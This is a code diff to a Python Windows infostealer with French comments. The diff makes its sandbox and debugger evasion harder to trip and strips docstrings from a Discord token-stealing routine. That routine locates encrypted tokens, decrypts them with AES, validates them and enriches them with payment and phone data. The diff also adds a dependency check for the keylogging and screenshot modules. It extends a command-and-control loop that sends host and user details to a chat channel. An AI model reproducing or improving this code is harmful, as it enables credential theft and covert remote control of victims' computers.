@@ -278,9 +278,10 @@ def _check_sandbox() -> bool:
         _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
     p1, p2 = PT(), PT()
     u32.GetCursorPos(ctypes.byref(p1))
-    time.sleep(3)
+    time.sleep(10)
     u32.GetCursorPos(ctypes.byref(p2))
-    if p1.x == p2.x and p1.y == p2.y:
+    dist = abs(p1.x - p2.x) + abs(p1.y - p2.y)
+    if dist < 5:
         return True
     dbg = _get_proc("kernel32.dll", "IsDebuggerPresent")
     if dbg and dbg():
@@ -370,7 +371,6 @@ def send(text: str, chat=None, header: str = ""):
           json={"chat_id": chat, "text": body[:4096], "parse_mode": "Markdown"})
 
 def send_tagged(tag: str, text: str, chat=None):
-    """Envoie avec en-tête machine + tag de section."""
     h = f"{_machine_header()}\n━━━━━━━━━━━━━━\n📦 *{tag}*"
     send(text, chat=chat, header=h)
 
@@ -717,16 +717,6 @@ def steal_extensions():
 # ── Discord token grab v6 ─────────────────────────────────────────────────────
 
 def steal_discord():
-    """
-    Grab Discord tokens v6.
-    - Tokens chiffrés AES-GCM (dQw4w9WgXcQ:, post-2023)
-    - Tokens plaintexte et MFA
-    - Discord, Canary, PTB, Dev, Store installs
-    - Validation /users/@me avec retry 429
-    - Enrichissement complet : payment, guilds, badges, nitro type, phone
-    - Attribution claire par machine dans chaque message
-    - Diagnostics d'échec remontés explicitement
-    """
     import tempfile, shutil as sh
 
     ap = os.getenv("APPDATA", "")
@@ -741,7 +731,6 @@ def steal_discord():
         "DiscordAlt":     Path(la) / "discord",
     }
 
-    # Couvre : chiffré dQw, user token 3-parts, MFA, bot tokens
     PATTERN = re.compile(
         r"(dQw4w9WgXcQ:[A-Za-z0-9+/=]{40,})"
         r"|([\w-]{24}\.[\w-]{6}\.[\w-]{27,38})"
@@ -783,7 +772,6 @@ def steal_discord():
             return None, str(e)
 
     def _decrypt_token(raw: str, key) -> tuple:
-        """Retourne (token_str | None, raison_échec | None)."""
         if raw.startswith("dQw4w9WgXcQ:"):
             if not key:
                 return None, "clé AES absente pour token chiffré"
@@ -799,7 +787,6 @@ def steal_discord():
         return (t, None) if t else (None, "token vide")
 
     def _validate_token(tok: str, retries: int = 4) -> tuple:
-        """Retourne (user_dict | None, raison | None)."""
         headers = {
             "Authorization": tok,
             "Content-Type":  "application/json",
@@ -888,9 +875,7 @@ def steal_discord():
         b = [v for k, v in BADGE_MAP.items() if flags & k]
         return ", ".join(b) if b else "aucun"
 
-    # ── collecte brute ────────────────────────────────────────────────────────
-
-    raw_map: dict[str, object] = {}  # raw -> key | None
+    raw_map: dict = {}
     diag_collection = []
 
     for install_name, install_base in DISCORD_INSTALLS.items():
@@ -915,9 +900,7 @@ def steal_discord():
         if found_in_install == 0 and ldb_path.exists():
             diag_collection.append(f"  [{install_name}] LDB scanné — 0 token brut trouvé")
 
-    # ── déchiffrement ─────────────────────────────────────────────────────────
-
-    tokens: dict[str, None] = {}  # token_str -> None (set mais ordonné)
+    tokens: dict = {}
     diag_decrypt = []
 
     for raw, key in raw_map.items():
@@ -927,8 +910,6 @@ def steal_discord():
         else:
             short = raw[:30] + "…"
             diag_decrypt.append(f"  échec déchiffrement `{short}`: {err}")
-
-    # ── validation + enrichissement ───────────────────────────────────────────
 
     valid_lines   = []
     invalid_count = 0
@@ -977,8 +958,6 @@ def steal_discord():
         )
         valid_lines.append(block)
 
-    # ── envoi résultats ───────────────────────────────────────────────────────
-
     hdr = _machine_header()
 
     if valid_lines:
@@ -1004,7 +983,6 @@ def steal_discord():
             msg += "\n*Validation:*\n" + "\n".join(diag_valid[:10])
         send(msg[:4096])
 
-    # ── résumé diagnostic même si tokens trouvés ─────────────────────────────
     if valid_lines and (diag_collection or diag_decrypt or invalid_count):
         diag_msg = (
             f"{hdr}\n━━━━━━━━━━━━━━\n"
@@ -1423,6 +1401,17 @@ def steal_all():
         except:
             pass
 
+# ── deps check ────────────────────────────────────────────────────────────────
+
+def _check_deps() -> str:
+    missing = []
+    for mod in ["win32crypt", "Crypto.Cipher.AES", "mss", "keyboard", "psutil", "PIL"]:
+        try:
+            _import(mod)
+        except:
+            missing.append(mod)
+    return "OK" if not missing else "MISSING: " + ", ".join(missing)
+
 # ── C2 polling loop ───────────────────────────────────────────────────────────
 
 _last_update   = 0
@@ -1498,11 +1487,13 @@ def _handle(text: str):
         )
 
 def c2_loop():
+    deps = _check_deps()
     send_tagged("ONLINE",
         f"🟢 *Connecté*\n"
         f"Host: `{socket.gethostname()}`\n"
         f"User: `{os.getenv('USERNAME')}`\n"
         f"Exe:  `{sys.executable}`\n"
+        f"Deps: `{deps}`\n"
         f"/help pour la liste des commandes"
     )
     backoff = _POLL_INTERVAL
